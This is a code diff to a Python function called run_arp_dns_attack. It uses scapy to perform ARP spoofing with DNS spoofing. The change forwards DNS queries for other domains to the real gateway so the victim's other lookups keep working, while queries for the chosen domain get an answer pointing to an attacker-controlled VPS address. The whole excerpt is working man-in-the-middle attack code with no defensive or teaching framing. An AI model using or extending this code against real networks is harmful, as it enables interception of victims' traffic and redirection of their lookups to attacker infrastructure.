@@ -325,7 +325,15 @@ def run_arp_dns_attack(
             return
         qname = dns.qd.qname.decode("utf-8", "replace").rstrip(".").lower()
         if qname != domain:
-            return  # everything else is forwarded unchanged by the kernel
+            # The kernel FORWARD rule drops target DNS queries on port 53, so
+            # forward non-target DNS queries ourselves toward the real gateway.
+            if gateway_mac:
+                forwarded_query = (
+                    scapy["Ether"](src=attacker_mac, dst=gateway_mac)
+                    / packet[scapy["IP"]]
+                )
+                scapy["sendp"](forwarded_query, iface=params.iface, verbose=False)
+            return
         qtype = int(getattr(dns.qd, "qtype", 1) or 1)
         answer = select_dns_answer(qtype, params.vps_ip, params.ipv6_address)
         if answer is None:
